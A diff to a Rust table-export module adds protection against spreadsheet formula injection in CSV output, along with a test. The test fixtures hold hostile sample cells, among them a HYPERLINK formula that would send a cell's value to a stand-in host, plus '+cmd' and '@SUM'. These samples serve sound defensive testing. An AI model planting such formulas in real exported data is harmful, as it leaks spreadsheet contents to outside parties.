@@ -100,7 +100,7 @@ impl View {
                 if i > 0 {
                     out.write_all(delimiter)?;
                 }
-                quoted(out, name)?;
+                quoted(out, &inert(name))?;
             }
             out.write_all(b"\r\n")?;
         }
@@ -115,7 +115,8 @@ impl View {
                 match &row[col] {
                     Value::Null => out.write_all(b"NULL")?,
                     Value::Number(n) => write!(out, "{n}")?,
-                    Value::Text(s) if csv || s == "NULL" || s.contains(['\t', '\r', '\n', '"']) => {
+                    Value::Text(s) if csv => quoted(out, &inert(s))?,
+                    Value::Text(s) if s == "NULL" || s.contains(['\t', '\r', '\n', '"']) => {
                         quoted(out, s)?
                     }
                     Value::Text(s) => out.write_all(s.as_bytes())?,
@@ -154,6 +155,16 @@ impl View {
             out.write_all(b"}")?;
         }
         out.write_all(b"\n]\n")
+    }
+}
+
+// Spreadsheets run CSV cells that start with these characters as formulas,
+// even when quoted. Prefix text, never numbers, so it stays inert (OWASP).
+fn inert(s: &str) -> std::borrow::Cow<'_, str> {
+    if s.starts_with(['=', '+', '-', '@', '\t', '\r']) {
+        format!("'{s}").into()
+    } else {
+        s.into()
     }
 }
 
@@ -310,6 +321,52 @@ mod tests {
         for name in ["~name.csv", "reports/~/hej.json", "./~/hej.csv"] {
             assert_eq!(crate::expand_home(name.into()).unwrap(), Path::new(name));
         }
+    }
+
+    #[test]
+    fn csv_keeps_text_out_of_spreadsheet_formulas() {
+        use Value::*;
+        let grid = Grid::new(
+            vec![
+                Column::new("=Name", "nvarchar", 8),
+                Column::new("Amount", "int", 8),
+            ],
+            vec![
+                vec![Text("=HYPERLINK(\"http://x/?\"&A2)".into()), Number(-5)],
+                vec![
+                    Text("+cmd".into()),
+                    Decimal {
+                        units: -15,
+                        scale: 1,
+                    },
+                ],
+                vec![Text("-2+3".into()), Float(-1.5)],
+                vec![Text("@SUM(A1)".into()), Null],
+                vec![Text("\tx".into()), Number(1)],
+                vec![Text("a=b".into()), Number(2)],
+            ],
+        );
+        let view = View::all(&grid);
+        let mut csv = Vec::new();
+        view.delimited(&mut csv, true).unwrap();
+        assert_eq!(
+            String::from_utf8(csv).unwrap(),
+            "\"'=Name\",\"Amount\"\r\n\
+             \"'=HYPERLINK(\"\"http://x/?\"\"&A2)\",-5\r\n\
+             \"'+cmd\",\"-1.5\"\r\n\
+             \"'-2+3\",\"-1.5\"\r\n\
+             \"'@SUM(A1)\",NULL\r\n\
+             \"'\tx\",1\r\n\
+             \"a=b\",2\r\n"
+        );
+        let mut tsv = Vec::new();
+        view.clipboard(&mut tsv).unwrap();
+        // Copied text stays exact. The user pastes it deliberately.
+        assert!(
+            String::from_utf8(tsv)
+                .unwrap()
+                .contains("\n+cmd\t-1.5\n-2+3\t")
+        );
     }
 
     #[test]
